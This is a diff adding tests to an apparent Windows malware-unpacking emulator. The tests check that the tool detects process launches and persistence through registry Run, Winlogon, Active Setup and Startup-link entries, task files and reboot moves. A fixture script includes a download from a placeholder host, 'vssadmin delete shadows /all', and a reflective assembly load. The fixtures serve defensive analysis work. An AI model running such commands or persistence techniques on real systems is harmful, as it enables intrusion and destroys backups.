@@ -4,19 +4,304 @@ import base64
 from hashlib import sha256
 from pathlib import Path
 import re
+import shutil
+import struct
+import subprocess
 import tempfile
 from types import SimpleNamespace
 import unittest
 from unittest.mock import patch
 
 import unpack_child
+import unpack_unicorn
 from tests.test_cli import pe_fixture
-from unpack import LayerWalker, Payload
+from unpack import LayerWalker, Payload, PE
 from unpack_oep import NothingUnpacked
 from unpack_script import World, command_contexts, command_parts, command_steps, script_commands, script_contexts, script_steps
 from unpack_start import Launch, Start, dll_invocation, split_command_line, started_as
+from unpack_win32io import Win32IO
 
 PATH = r"C:\My Files\a.exe"
+
+
+class WindowsLaunchTests(unittest.TestCase):
+    def setUp(self):
+        self.io = Win32IO(None, 8, Start.first(b"parent", "parent.exe"), 0x140000000, {})
+        self.io.cwd = r"C:\Work"
+        self.io.directories[self.io.cwd.casefold()] = self.io.cwd
+
+    def drop(self, path, data=None):
+        data = bytes(pe_fixture()) if data is None else data
+        item = {"path": path, "data": bytearray(data)}
+        self.io.disk[path.casefold()] = item
+        return item
+
+    def test_bare_name_search_and_explicit_application(self):
+        cwd = self.drop(r"C:\Work\go.exe")
+        first = self.drop(r"C:\Users\Alex\Desktop\go.exe")
+        last = self.drop(r"C:\Tools\go.exe")
+        self.io.expand = lambda text: r"C:\Tools" if text == "%PATH%" else text
+        self.assertTrue(self.io.resolve_process("go token")[0] is first)
+        self.assertTrue(self.io.resolve_process("caller token", "go.exe")[0] is cwd)
+        self.io.remove_path(first["path"].casefold())
+        self.io.remove_path(cwd["path"].casefold())
+        self.assertTrue(self.io.resolve_process("go token")[0] is last)
+        self.assertIsNone(self.io.resolve_process(r".\go token")[0])
+        self.assertIsNone(self.io.resolve_process("caller token", "go.exe")[0])
+
+    def test_startup_link_uses_final_target_arguments_and_working_directory(self):
+        target = self.drop(r"C:\Work\a.exe")
+        startup = r"C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup\test.lnk"
+        header = struct.pack("<I16sI", 0x4C, bytes.fromhex("0114020000000000c000000000000046"), 0xB8) + bytes(52)
+        link = header + b"".join(struct.pack("<H", len(text)) + text.encode("utf-16le")
+                                 for text in (target["path"], r"C:\Work", '"two words"')) + bytes(4)
+        self.drop(startup, link)
+        target["data"] += b"final overlay"
+        self.io.resolve_scheduled_launches()
+        launch, = target["launches"]
+        self.assertEqual((launch.run, launch.command, launch.cwd, launch.program_digest),
+                         ("scheduled", r'"C:\Work\a.exe" "two words"', r"C:\Work", sha256(target["data"]).hexdigest()))
+        self.assertIn("Startup", launch.how)
+        self.io.remove_path(startup.casefold())
+        self.assertIsNone(self.io.reported_launch(launch))
+
+    def test_additional_registry_start_entries_obey_registration_lifetime(self):
+        target = self.drop(r"C:\Work\a.exe")
+        cases = (
+            (r"HKLM\Software\Microsoft\Windows\CurrentVersion\RunServicesOnce", "Demo", target["path"], None),
+            (r"HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon", "Userinit", target["path"] + ",", "scheduled"),
+            (r"HKLM\Software\Microsoft\Active Setup\Installed Components\{1234}", "StubPath", target["path"], None),
+            (r"HKCU\Environment", "UserInitMprLogonScript", target["path"], "scheduled"),
+            (r"HKCU\Control Panel\Desktop", "SCRNSAVE.EXE", target["path"], None),
+        )
+        for key, name, value, expected in cases:
+            with self.subTest(key=key):
+                for command, run, service, registration, cwd in self.io.registry_actions(key, "create", name, value, True):
+                    self.io.note_started(command, service, cwd=cwd, run=run, registration=registration)
+                self.io.resolve_scheduled_launches()
+                observed = [way for launch in target.get("launches", ()) if (way := self.io.reported_launch(launch))]
+                launch, = observed
+                self.assertEqual((launch.run, launch.uncertain, launch.command), (expected, expected is None, f'"{target["path"]}"'))
+                self.io.registry_actions(key, "delete", name, "", True)
+                self.assertIsNone(self.io.reported_launch(launch))
+
+    def test_registry_import_and_reboot_moves_read_offline_state(self):
+        target = self.drop(r"C:\Work\a.exe")
+        content = ('Windows Registry Editor Version 5.00\n\n'
+                   '[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\n'
+                   '"Demo"="C:\\\\Work\\\\a.exe"\n')
+        self.drop(r"C:\Work\launch.reg", content.encode("utf-16"))
+        self.io.note_started("reg import launch.reg")
+        self.io.resolve_scheduled_launches()
+        launch, = target["launches"]
+        self.assertEqual((launch.run, launch.path), ("scheduled", target["path"]))
+        write, = self.io.registry_imports
+        self.assertEqual((write["name"], write["value"]), ("Demo", target["path"]))
+        key = r"HKLM\System\CurrentControlSet\Control\Session Manager"
+        name = "PendingFileRenameOperations"
+        self.io.registry_actions(key, "create", name, r"\??\C:\Work\a.exe | !\??\C:\Work\b.exe", True)
+        self.assertEqual(self.io.reboot_moves, [(r"C:\Work\a.exe", r"C:\Work\b.exe")])
+        self.io.registry_actions(key, "delete", name, "", True)
+        self.assertFalse(self.io.reboot_moves)
+        self.assertIsNotNone(self.io.created(target["path"]))
+
+    def test_task_file_without_scheduler_registration_is_only_possible(self):
+        target = self.drop(r"C:\Work\a.exe")
+        path = r"C:\Windows\System32\Tasks\Fixture"
+        self.drop(path, b'<Task><Actions><Exec><Command>C:\\Work\\a.exe</Command><Arguments>demo</Arguments>'
+                        b'</Exec></Actions></Task>')
+        self.io.resolve_scheduled_launches()
+        launch, = target["launches"]
+        self.assertEqual((launch.how, launch.run, launch.uncertain, launch.command),
+                         ("Task file", None, True, r'"C:\Work\a.exe" demo'))
+        self.io.remove_path(path.casefold())
+        self.assertIsNone(self.io.reported_launch(launch))
+
+    def test_an_image_starts_under_any_name_except_through_its_association(self):
+        for name, shell, followed in (("photo.zip", False, True), ("photo.zip", True, False), ("setup.pif", True, True)):
+            with self.subTest(name=name, shell=shell):
+                item = self.drop("C:\\Work\\" + name)
+                self.assertFalse(self.io.needs_association(item))
+                self.io.note_started(f'"{item["path"]}" one', shell=shell)
+                self.assertEqual([way.run for way in item.pop("launches", ())], ["started"] * followed)
+        self.assertTrue(self.io.needs_association(self.drop(r"C:\Work\disk.iso", b"\0" * 64)))
+
+    def test_what_a_script_does_without_a_new_file_is_kept(self):
+        source = (b'iwr https://example.invalid/a -OutFile x.dat\nvssadmin delete shadows /all\n'
+                  b'[Reflection.Assembly]::Load([Convert]::FromBase64String("TVqQAAMA")) | Out-Null\n')
+        script = self.drop(r"C:\Work\a.ps1", source)
+        self.io.note_started(f'powershell -File "{script["path"]}"')
+        self.assertEqual(self.io.script_actions, {("download-url", "https://example.invalid/a"): False,
+                                                  ("windows-tool", "vssadmin delete shadows /all"): False})
+        self.assertEqual(self.io.script_bytes, {("assembly-bytes", b"MZ\x90\0\x03\0"): False})
+
+    def test_dll_runners_find_default_extension_and_preserve_calls(self):
+        data = pe_fixture()
+        struct.pack_into("<H", data, 0x96, 0x2022)
+        item = self.drop(r"C:\Work\module.dll", data)
+        self.io.note_started(r'rundll32 module,#23 "two words"')
+        self.io.note_started(r'regsvr32 /i:"also two" module.dll')
+        sources = [(way.how, way.dll_calls) for way in item["launches"]]
+        self.assertEqual(sources, [("rundll32", (("rundll32", "#23", '"two words"'),)),
+                                   ("regsvr32", (("register", "DllRegisterServer", ""), ("install", "DllInstall", "also two")))])
+
+    @unittest.skipIf(unpack_unicorn.unicorn_problem(), "requires Unicorn")
+    def test_direct_launch_apis_follow_local_files_on_both_widths(self):
+        source = r"""
+#include <windows.h>
+#include <shellapi.h>
+#include <process.h>
+#include <stdio.h>
+#include <winternl.h>
+#include <ktmw32.h>
+#include "payload.h"
+#include "library.h"
+
+typedef LONG (NTAPI *MAKE)(void **, UNICODE_STRING *, void *, UNICODE_STRING *, UNICODE_STRING *, void *,
+                            void *, void *, void *, void *, ULONG);
+typedef LONG (NTAPI *START)(HANDLE *, HANDLE *, ULONG, ULONG, void *, void *, ULONG, ULONG, void *, void *, void *);
+typedef LONG (NTAPI *START_RTL)(UNICODE_STRING *, ULONG, void *, void *, void *, HANDLE, BOOLEAN, HANDLE, HANDLE, void *);
+
+static UNICODE_STRING counted(WCHAR *text) {
+    USHORT size = lstrlenW(text) * sizeof(WCHAR);
+    UNICODE_STRING result = {size, size + sizeof(WCHAR), text};
+    return result;
+}
+
+static void drop_bytes(const char *name, const unsigned char *data, DWORD size) {
+    HANDLE h = CreateFileA(name, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
+    DWORD n;
+    WriteFile(h, data, size, &n, 0);
+    CloseHandle(h);
+}
+
+#define drop(name) drop_bytes(name, payload, sizeof(payload))
+#define dll(name) drop_bytes(name ".dll", library, sizeof(library))
+
+int main(void) {
+    STARTUPINFOA a = {sizeof(a)};
+    STARTUPINFOW w = {sizeof(w)};
+    PROCESS_INFORMATION p;
+    SHELLEXECUTEINFOW s = {sizeof(s), SEE_MASK_NOCLOSEPROCESS | SEE_MASK_FLAG_NO_UI};
+    SetEnvironmentVariableA("PATH", "C:\\Tools");
+    CreateDirectoryA("C:\\Tools", 0);
+    CreateDirectoryA("C:\\Child", 0);
+    drop("C:\\Tools\\space name.exe");
+    CreateProcessA(0, "space name.exe alpha", 0, 0, 0, 0, 0, "C:\\Child", &a, &p);
+    drop("suspend.exe");
+    if (CreateProcessW(L"suspend.exe", L"custom /two", 0, 0, 0, CREATE_SUSPENDED | CREATE_UNICODE_ENVIRONMENT,
+                       L"CONFIRM=yes\0", 0, &w, &p)) {
+        MoveFileA("suspend.exe", "moved.exe");
+        ResumeThread(p.hThread);
+    }
+    drop("run.exe");
+    WinExec("run.exe three", SW_HIDE);
+    drop("C:\\Child\\shell.exe");
+    s.lpFile = L"shell.exe";
+    s.lpParameters = L"four";
+    s.lpDirectory = L"C:\\Child";
+    s.lpVerb = L"runas";
+    ShellExecuteExW(&s);
+    drop("system.exe");
+    system("system.exe five");
+    drop("wsystem.exe");
+    _wsystem(L"wsystem.exe six");
+    drop("popen.exe");
+    FILE *stream = _popen("popen.exe seven", "r");
+    if (stream) _pclose(stream);
+    drop("spawn.exe");
+    const char *argv[] = {"alias", "eight", 0};
+    _spawnv(_P_WAIT, "spawn.exe", argv);
+    HMODULE native = GetModuleHandleW(L"ntdll.dll");
+    MAKE make = (MAKE)GetProcAddress(native, "RtlCreateProcessParametersEx");
+    START launch = (START)GetProcAddress(native, "NtCreateUserProcess");
+    START_RTL launch_rtl = (START_RTL)GetProcAddress(native, "RtlCreateUserProcess");
+    UNICODE_STRING path = counted(L"\\??\\C:\\Users\\Alex\\Desktop\\native.exe");
+    UNICODE_STRING cmd = counted(L"native.exe nine");
+    UNICODE_STRING cwd = counted(L"C:\\Child");
+    ULONG_PTR creation[11] = {sizeof(creation)}, result[32] = {sizeof(result)};
+    ULONG_PTR attributes[] = {5 * sizeof(ULONG_PTR), 0x20005, path.Length, (ULONG_PTR)path.Buffer, 0};
+    void *parameters = 0;
+    drop("native.exe");
+    if (make && launch && !make(&parameters, &path, 0, &cwd, &cmd, L"CONFIRM=native\0", 0, 0, 0, 0, 1))
+        launch(&p.hProcess, &p.hThread, MAXIMUM_ALLOWED, MAXIMUM_ALLOWED, 0, 0, 0, 0, parameters, creation, attributes);
+    path = counted(L"\\??\\C:\\Users\\Alex\\Desktop\\rtl.exe");
+    cmd = counted(L"rtl.exe ten");
+    drop("rtl.exe");
+    if (make && launch_rtl && !make(&parameters, &path, 0, &cwd, &cmd, 0, 0, 0, 0, 0, 1) &&
+        !launch_rtl(&path, 0, parameters, 0, 0, 0, FALSE, 0, 0, result))
+        ResumeThread((HANDLE)result[2]);
+    dll("local-a"); dll("local-w"); dll("local-xa"); dll("local-xw");
+    LoadLibraryA("local-a");
+    LoadLibraryW(L"local-w.dll");
+    LoadLibraryExA("local-xa.dll", 0, 0);
+    LoadLibraryExW(L"local-xw.dll", 0, 0);
+    drop("original.exe");
+    if (CreateHardLinkA("link.exe", "original.exe", 0)) {
+        DeleteFileA("original.exe");
+        WinExec("link.exe eleven", SW_HIDE);
+    }
+    drop("staged.exe");
+    HANDLE tx = CreateTransaction(0, 0, 0, 0, 0, 0, 0);
+    if (tx != INVALID_HANDLE_VALUE && MoveFileTransactedA("staged.exe", "committed.exe", 0, 0, 0, tx)
+        && CommitTransaction(tx))
+        WinExec("committed.exe twelve", SW_HIDE);
+    drop("exec.exe");
+    _execv("exec.exe", argv);
+    return 99;
+}
+"""
+        machines = ("i686-w64-mingw32-gcc", "x86_64-w64-mingw32-gcc")
+        if not all(map(shutil.which, machines)):
+            self.skipTest("requires MinGW for x86 and x64")
+        for gcc in machines:
+            with self.subTest(gcc=gcc), tempfile.TemporaryDirectory() as directory:
+                folder = Path(directory)
+                (folder / "payload.c").write_text('#include <stdio.h>\nint main(void) { puts("child reached"); return 0; }\n')
+                (folder / "library.c").write_text(
+                    '#include <windows.h>\n'
+                    'BOOL WINAPI DllMain(HINSTANCE module, DWORD reason, LPVOID reserved) {\n'
+                    '    if (reason == DLL_PROCESS_ATTACH) {\n'
+                    '        const char text[] = "library attached\\n"; DWORD written;\n'
+                    '        WriteFile(GetStdHandle(STD_OUTPUT_HANDLE), text, sizeof(text)-1, &written, 0);\n'
+                    '    }\n    return TRUE;\n}\n')
+                (folder / "launch.c").write_text(source)
+
+                def compile(name, *libraries):
+                    subprocess.run([gcc, "-s", "-O1", "-fno-builtin", f"{name}.c", "-o", f"{name}.exe", *libraries],
+                                   cwd=folder, check=True, capture_output=True, timeout=30)
+                    return (folder / f"{name}.exe").read_bytes()
+
+                payload = compile("payload")
+                (folder / "payload.h").write_text("static const unsigned char payload[] = {" + ",".join(map(str, payload)) + "};")
+                library = compile("library", "-shared")
+                (folder / "library.h").write_text("static const unsigned char library[] = {" + ",".join(map(str, library)) + "};")
+                data = compile("launch", "-lshell32", "-lktmw32")
+                start = Start.first(data, "launch.exe")
+                try:
+                    details = unpack_unicorn.run_unicorn_unpack(data, PE.parse(data), start, folder / "parent", 15, None)[4]
+                except NothingUnpacked as exc:
+                    details = exc.details
+                observed = {Path(item["path"].replace("\\", "/")).name: Launch(**item) for item in details["started_files"]}
+                expected = {"space name.exe": ("CreateProcessA", "alpha"), "suspend.exe": ("CreateProcessW (resumed)", "/two"),
+                            "run.exe": ("WinExec", "three"), "shell.exe": ("ShellExecuteEx (runas)", "four"),
+                            "system.exe": ("system", "five"), "wsystem.exe": ("_wsystem", "six"),
+                            "popen.exe": ("_popen", "seven"), "spawn.exe": ("_spawnv", "eight"), "exec.exe": ("_execv", "eight"),
+                            "native.exe": ("NtCreateUserProcess", "nine"), "rtl.exe": ("RtlCreateUserProcess (resumed)", "ten"),
+                            "link.exe": ("WinExec", "eleven"), "committed.exe": ("WinExec", "twelve")}
+                self.assertEqual({name: (way.how, way.command.rsplit(" ", 1)[-1]) for name, way in observed.items() if not way.mapped_dll},
+                                 expected, (details["unimplemented_apis"], details["model_errors"], details.get("behavior")))
+                self.assertEqual({name: way.how for name, way in observed.items() if way.mapped_dll},
+                                 {"local-a.dll": "LoadLibraryA", "local-w.dll": "LoadLibraryW",
+                                  "local-xa.dll": "LoadLibraryExA", "local-xw.dll": "LoadLibraryExW"})
+                self.assertEqual(details["behavior"]["printed"].count("library attached"), 4)
+                self.assertEqual((observed["space name.exe"].cwd, observed["shell.exe"].cwd), (r"C:\Child", r"C:\Child"))
+                self.assertEqual((observed["native.exe"].cwd, observed["rtl.exe"].cwd), (r"C:\Child", r"C:\Child"))
+                resumed = Start(payload, observed["suspend.exe"])
+                self.assertEqual(resumed.windows_state({}, {})[0], {"CONFIRM": "yes"})
+                with self.assertRaises(NothingUnpacked) as child:
+                    unpack_unicorn.run_unicorn_unpack(payload, PE.parse(payload), resumed, folder / "child", 10, None)
+                self.assertEqual(child.exception.details["behavior"]["printed"], ["child reached"])
 
 
 class CommandLineTests(unittest.TestCase):
@@ -217,6 +502,13 @@ class CommandLineTests(unittest.TestCase):
                                    [(two, b"MZ")])
         self.assertEqual([(way.program, way.command) for way in (start, *start.of(b"MZ unpacked").others)],
                          [(one, "a.exe 1"), (two, "a.exe 3"), (one, "a.exe 2")])
+
+    def test_report_keeps_observed_launches_beyond_emulation_limit(self):
+        ways = [Launch(PATH, f'"{PATH}" {n}', how="CreateProcessW", order=n) for n in range(7)]
+        data = bytes(pe_fixture())
+        start, = Start.of_payloads([(f"written to {PATH}", "file.exe", data)], list(map(vars, ways)))
+        self.assertEqual(len(start.others), 3)
+        self.assertEqual(start.recorded_launches, tuple(ways))
 
     def test_depth_limit_only_reaches_the_program_above_it(self):
         walker = LayerWalker(None, SimpleNamespace(max_output=1, time_limit=1, recursive=True), None)
